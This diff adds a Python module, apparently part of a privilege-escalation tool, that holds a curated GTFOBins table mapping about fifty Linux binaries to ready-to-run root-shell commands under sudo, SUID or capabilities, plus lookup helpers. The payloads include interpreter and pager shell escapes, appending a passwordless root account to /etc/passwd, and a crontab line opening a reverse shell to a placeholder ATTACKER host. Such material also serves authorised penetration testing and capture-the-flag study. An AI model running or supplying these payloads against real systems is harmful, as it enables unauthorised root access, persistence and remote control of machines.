@@ -1,0 +1,156 @@
+"""A curated slice of GTFOBins: how a given binary becomes a root shell when it
+runs with extra privilege (via sudo, the SUID bit, or a Linux capability).
+
+Payloads are verbatim-ready. The placeholder {p} is the binary's full path.
+Data derived from https://gtfobins.github.io (CC BY 3.0); see CREDITS.md.
+
+shortcut: a hand-picked ~50 binaries, not the full GTFOBins set. Add more entries
+here when a box has a SUID/sudo binary rootcause does not yet know.
+"""
+from __future__ import annotations
+
+import re
+
+# For each binary: {function: command-template}. Functions we use:
+#   sudo  - full command to run (you already have the sudo right to this binary)
+#   suid  - full command to run (binary has the SUID bit, euid=root)
+#   capabilities - full command (binary has cap_setuid+ep or similar)
+GTFOBINS: dict[str, dict[str, str]] = {
+    # --- shells & language interpreters -------------------------------------
+    "bash": {"sudo": "sudo {p}", "suid": "{p} -p"},
+    "sh": {"sudo": "sudo {p}", "suid": "{p} -p"},
+    "dash": {"sudo": "sudo {p}", "suid": "{p} -p"},
+    "zsh": {"sudo": "sudo {p}", "suid": "{p}"},
+    "ksh": {"sudo": "sudo {p}", "suid": "{p} -p"},
+    "python": {
+        "sudo": "sudo {p} -c 'import os; os.system(\"/bin/sh\")'",
+        "suid": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+        "capabilities": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+    },
+    "python2": {
+        "sudo": "sudo {p} -c 'import os; os.system(\"/bin/sh\")'",
+        "suid": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+        "capabilities": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+    },
+    "python3": {
+        "sudo": "sudo {p} -c 'import os; os.system(\"/bin/sh\")'",
+        "suid": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+        "capabilities": "{p} -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'",
+    },
+    "perl": {
+        "sudo": "sudo {p} -e 'exec \"/bin/sh\";'",
+        "suid": "{p} -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/sh\";'",
+        "capabilities": "{p} -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/sh\";'",
+    },
+    "ruby": {
+        "sudo": "sudo {p} -e 'exec \"/bin/sh\"'",
+        "suid": "{p} -e 'Process::Sys.setuid(0); exec \"/bin/sh\"'",
+    },
+    "php": {"sudo": "sudo {p} -r 'system(\"/bin/sh\");'"},
+    "lua": {
+        "sudo": "sudo {p} -e 'os.execute(\"/bin/sh\")'",
+        "suid": "{p} -e 'os.execute(\"/bin/sh\")'",
+    },
+    "node": {
+        "sudo": "sudo {p} -e 'require(\"child_process\").spawn(\"/bin/sh\",{stdio:[0,1,2]})'",
+        "suid": "{p} -e 'require(\"child_process\").spawn(\"/bin/sh\",{stdio:[0,1,2]})'",
+    },
+    "awk": {"sudo": "sudo {p} 'BEGIN {system(\"/bin/sh\")}'", "suid": "{p} 'BEGIN {system(\"/bin/sh\")}'"},
+    "gawk": {"sudo": "sudo {p} 'BEGIN {system(\"/bin/sh\")}'", "suid": "{p} 'BEGIN {system(\"/bin/sh\")}'"},
+    # --- editors & pagers ---------------------------------------------------
+    "vim": {
+        "sudo": "sudo {p} -c ':!/bin/sh'",
+        "suid": "{p} -c ':py3 import os; os.setuid(0); os.execl(\"/bin/sh\",\"sh\",\"-c\",\"reset; exec sh\")'",
+    },
+    "vi": {"sudo": "sudo {p} -c ':!/bin/sh'"},
+    "rvim": {"sudo": "sudo {p} -c ':!/bin/sh'"},
+    "nano": {"sudo": "sudo {p}", "suid": "{p}"},
+    "ed": {"sudo": "sudo {p}", "suid": "{p}"},
+    "less": {"sudo": "sudo {p} /etc/profile", "suid": "{p} /etc/profile"},
+    "more": {"sudo": "sudo {p} /etc/profile"},
+    "man": {"sudo": "sudo {p} man"},
+    "pico": {"sudo": "sudo {p}"},
+    # --- file / archive / transfer -----------------------------------------
+    "find": {
+        "sudo": "sudo {p} . -exec /bin/sh \\; -quit",
+        "suid": "{p} . -exec /bin/sh -p \\; -quit",
+    },
+    "tar": {"sudo": "sudo {p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"},
+    "zip": {"sudo": "TF=$(mktemp -u); sudo {p} $TF /etc/hosts -T -TT 'sh #'"},
+    "env": {"sudo": "sudo {p} /bin/sh", "suid": "{p} /bin/sh -p"},
+    "nmap": {"sudo": "TF=$(mktemp); echo 'os.execute(\"/bin/sh\")' > $TF; sudo {p} --script=$TF"},
+    "cp": {"suid": "# write primitive: overwrite a root-owned file, e.g. forge /etc/passwd then su"},
+    "tee": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} -a /etc/passwd"},
+    "dd": {"sudo": "echo 'hacker::0:0::/root:/bin/sh' | sudo {p} of=/etc/passwd oflag=append conv=notrunc"},
+    "sed": {"sudo": "sudo {p} -n '1e exec sh 1>&0' /etc/hosts"},
+    "xargs": {"sudo": "sudo {p} -a /dev/null /bin/sh", "suid": "{p} -a /dev/null /bin/sh -p"},
+    "socat": {"sudo": "sudo {p} stdin exec:/bin/sh"},
+    "git": {"sudo": "sudo {p} -p help config  # then: !/bin/sh"},
+    # --- system / service management ---------------------------------------
+    "gdb": {
+        "sudo": "sudo {p} -nx -ex 'python import os; os.execl(\"/bin/sh\",\"sh\",\"-p\")' -ex quit",
+        "suid": "{p} -nx -ex 'python import os; os.setuid(0); os.execl(\"/bin/sh\",\"sh\",\"-p\")' -ex quit",
+        "capabilities": "{p} -nx -ex 'python import os; os.setuid(0); os.execl(\"/bin/sh\",\"sh\",\"-p\")' -ex quit",
+    },
+    "make": {"sudo": "COMMAND='/bin/sh'; sudo {p} -s --eval=$'x:\\n\\t-'\"$COMMAND\""},
+    "systemctl": {"sudo": "# create a unit whose ExecStart runs your command, then: sudo {p} link /path/to/unit && sudo {p} start <unit>"},
+    "journalctl": {"sudo": "sudo {p}  # pages via less; then: !/bin/sh"},
+    "apt": {"sudo": "sudo {p} changelog apt  # then: !/bin/sh"},
+    "apt-get": {"sudo": "sudo {p} update -o APT::Update::Pre-Invoke::=/bin/sh"},
+    "docker": {"sudo": "sudo {p} run -v /:/mnt --rm -it alpine chroot /mnt sh"},
+    "mount": {"sudo": "# if allowed: mount a crafted image, or abuse to read/write root files"},
+    "crontab": {"sudo": "sudo {p} -e  # add: * * * * * /bin/bash -c 'bash -i >& /dev/tcp/ATTACKER/4444 0>&1'"},
+    "flock": {"sudo": "sudo {p} -u / /bin/sh"},
+    "ionice": {"sudo": "sudo {p} /bin/sh"},
+    "nice": {"sudo": "sudo {p} /bin/sh"},
+    "timeout": {"sudo": "sudo {p} --foreground 7d /bin/sh"},
+    "stdbuf": {"sudo": "sudo {p} -i0 /bin/sh"},
+    "watch": {"sudo": "sudo {p} -x sh -c 'reset; exec sh 1>&0 2>&0'"},
+}
+
+# Binaries whose exploit is a file read/write primitive, not a direct shell.
+# Flag them clearly so the user knows to expect manual steps.
+WRITE_PRIMITIVE = {"cp", "tee", "dd", "sed", "dmtr", "vim", "nano", "ed"}
+
+# Binaries that need an interactive follow-up keystroke after the command runs.
+HINTS = {
+    "less": "inside the pager, type:  !/bin/sh",
+    "more": "inside the pager, type:  !/bin/sh  (needs output taller than the screen)",
+    "man": "inside the pager, type:  !/bin/sh",
+    "journalctl": "when it pages, type:  !/bin/sh",
+    "git": "at the pager, type:  !/bin/sh",
+    "nano": "press ^R then ^X and run:  reset; sh 1>&0 2>&0",
+    "ed": "type:  !/bin/sh",
+    "vi": "if :! is blocked, try:  :set shell=/bin/sh  then  :shell",
+}
+
+
+# Distro-specific names that are really a known binary.
+ALIASES = {"vim.basic": "vim", "vim.tiny": "vim", "view": "vim", "rview": "vim",
+           "mawk": "awk", "python3m": "python3", "busybox": "sh"}
+
+
+def normalise(name: str) -> str:
+    """Map a path or versioned name to a GTFOBins key (/usr/bin/python3.11 -> python3)."""
+    base = name.rsplit("/", 1)[-1]
+    if base in GTFOBINS:
+        return base
+    if base in ALIASES:
+        return ALIASES[base]
+    m = re.match(r"(python[23]?)", base)  # python3.11 -> python3, python2.7 -> python2
+    if m and m.group(1) in GTFOBINS:
+        return m.group(1)
+    stripped = base.rstrip("0123456789.")
+    if stripped in GTFOBINS:
+        return stripped
+    return base
+
+
+def lookup(name: str, function: str) -> str | None:
+    """Return a ready command for (binary, function), or None if unknown."""
+    entry = GTFOBINS.get(normalise(name))
+    if not entry:
+        return None
+    tmpl = entry.get(function)
+    # payloads contain literal shell braces, so a plain replace beats str.format
+    return tmpl.replace("{p}", name) if tmpl else None
